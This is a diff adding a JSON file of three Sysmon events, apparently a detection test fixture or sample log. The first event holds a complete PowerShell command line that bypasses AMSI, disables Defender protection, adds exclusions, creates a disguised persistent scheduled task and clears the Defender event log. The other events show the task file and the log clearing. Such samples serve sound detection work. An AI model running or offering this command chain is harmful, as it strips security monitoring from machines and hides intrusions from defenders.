@@ -1,0 +1,125 @@
+[
+  {
+    "Event": {
+      "System": {
+        "Provider": "Microsoft-Windows-Sysmon",
+        "ProviderGuid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}",
+        "EventID": 1,
+        "Version": 5,
+        "Level": 4,
+        "Task": 1,
+        "Opcode": 0,
+        "Keywords": "0x8000000000000000",
+        "Channel": "Microsoft-Windows-Sysmon/Operational",
+        "Computer": "DEV-WS-019.corp.contoso.local",
+        "TimeCreated": "2026-12-11T22:08:47.613Z",
+        "EventRecordID": 18007,
+        "ExecutionProcessID": 1232,
+        "ExecutionThreadID": 4521,
+        "SecurityUserID": "S-1-5-21-1348729841-2998374655-1193827464-6203"
+      },
+      "EventData": {
+        "RuleName": "-",
+        "UtcTime": "2026-12-11 22:08:47.613",
+        "ProcessGuid": "{3a7b6c40-c1d8-5e22-4f17-000000001001}",
+        "ProcessId": 8955,
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "FileVersion": "10.0.22631.1 (WinBuild.160101.0800)",
+        "Description": "Windows PowerShell",
+        "Product": "Microsoft(r) Windows(r) Operating System",
+        "Company": "Microsoft Corporation",
+        "OriginalFileName": "PowerShell.EXE",
+        "CommandLine": "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true); Set-MpPreference -DisableRealtimeMonitoring $true -DisableCloudProtection $true -MAPSReporting Disabled; Add-MpPreference -ExclusionProcess 'powershell.exe' -ExclusionPath 'C:\\ProgramData\\DevToolsCache'; Register-ScheduledTask -TaskName 'MicrosoftEdgeUpdater' -Action (New-ScheduledTaskAction -Execute 'powershell.exe' -Argument '-WindowStyle Hidden -Command \\\"Set-MpPreference -DisableRealtimeMonitoring $true\\\"') -Trigger (New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(10) -RepetitionInterval (New-TimeSpan -Minutes 5)); Start-Process wevtutil -ArgumentList 'cl','Microsoft-Windows-Windows-Defender/Operational' -WindowStyle Hidden\"",
+        "CurrentDirectory": "C:\\Windows\\system32\\",
+        "User": "CORP\\a.patel",
+        "LogonGuid": "{3a7b6c40-c1d8-5e22-4f17-000000001400}",
+        "LogonId": "0x8a3c1",
+        "TerminalSessionId": 1,
+        "IntegrityLevel": "High",
+        "Hashes": "SHA1=63BFA97A94FFB8E0FBE2A6B49B1DD0C1F74DB36B,SHA256=9F1F27F4C1DDC7F3B8B0D99EBC5FCBBA85F4D85D1C53DB3E5BE48E0CD8D88F8D,IMPHASH=5456CE8B5B68FE2B4E7F0A9C5C7C5C7C",
+        "ParentProcessGuid": "{3a7b6c40-c1d8-5e22-4f17-000000001002}",
+        "ParentProcessId": 5402,
+        "ParentImage": "C:\\Windows\\System32\\taskeng.exe",
+        "ParentCommandLine": "taskeng.exe {A1B2C3D4-E5F6-4A5B-9C8D-7E8F9A0B1C2D} S-1-5-...",
+        "ParentUser": "CORP\\a.patel"
+      }
+    }
+  },
+  {
+    "Event": {
+      "System": {
+        "Provider": "Microsoft-Windows-Sysmon",
+        "ProviderGuid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}",
+        "EventID": 11,
+        "Version": 2,
+        "Level": 4,
+        "Task": 11,
+        "Opcode": 0,
+        "Keywords": "0x8000000000000000",
+        "Channel": "Microsoft-Windows-Sysmon/Operational",
+        "Computer": "DEV-WS-019.corp.contoso.local",
+        "TimeCreated": "2026-12-11T22:08:48.119Z",
+        "EventRecordID": 18008,
+        "ExecutionProcessID": 1232,
+        "ExecutionThreadID": 4521,
+        "SecurityUserID": "S-1-5-21-1348729841-2998374655-1193827464-6203"
+      },
+      "EventData": {
+        "RuleName": "-",
+        "UtcTime": "2026-12-11 22:08:48.119",
+        "ProcessGuid": "{3a7b6c40-c1d8-5e22-4f17-000000001003}",
+        "ProcessId": 8955,
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "TargetFilename": "C:\\Windows\\System32\\Tasks\\MicrosoftEdgeUpdater",
+        "CreationUtcTime": "2026-12-11 22:08:48.119",
+        "User": "CORP\\a.patel"
+      }
+    }
+  },
+  {
+    "Event": {
+      "System": {
+        "Provider": "Microsoft-Windows-Sysmon",
+        "ProviderGuid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}",
+        "EventID": 1,
+        "Version": 5,
+        "Level": 4,
+        "Task": 1,
+        "Opcode": 0,
+        "Keywords": "0x8000000000000000",
+        "Channel": "Microsoft-Windows-Sysmon/Operational",
+        "Computer": "DEV-WS-019.corp.contoso.local",
+        "TimeCreated": "2026-12-11T22:08:49.002Z",
+        "EventRecordID": 18009,
+        "ExecutionProcessID": 1232,
+        "ExecutionThreadID": 4521,
+        "SecurityUserID": "S-1-5-21-1348729841-2998374655-1193827464-6203"
+      },
+      "EventData": {
+        "RuleName": "-",
+        "UtcTime": "2026-12-11 22:08:49.002",
+        "ProcessGuid": "{3a7b6c40-c1d8-5e22-4f17-000000001004}",
+        "ProcessId": 9012,
+        "Image": "C:\\Windows\\System32\\wevtutil.exe",
+        "FileVersion": "10.0.22631.0 (WinBuild.160101.0800)",
+        "Description": "Event Log Command Line Utility",
+        "Product": "Microsoft(r) Windows(r) Operating System",
+        "Company": "Microsoft Corporation",
+        "OriginalFileName": "WEVTUTIL.EXE",
+        "CommandLine": "wevtutil cl \"Microsoft-Windows-Windows-Defender/Operational\"",
+        "CurrentDirectory": "C:\\Windows\\system32\\",
+        "User": "CORP\\a.patel",
+        "LogonGuid": "{3a7b6c40-c1d8-5e22-4f17-000000001400}",
+        "LogonId": "0x8a3c1",
+        "TerminalSessionId": 1,
+        "IntegrityLevel": "High",
+        "Hashes": "SHA1=,SHA256=,IMPHASH=",
+        "ParentProcessGuid": "{3a7b6c40-c1d8-5e22-4f17-000000001001}",
+        "ParentProcessId": 8955,
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentCommandLine": "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command ...",
+        "ParentUser": "CORP\\a.patel"
+      }
+    }
+  }
+]
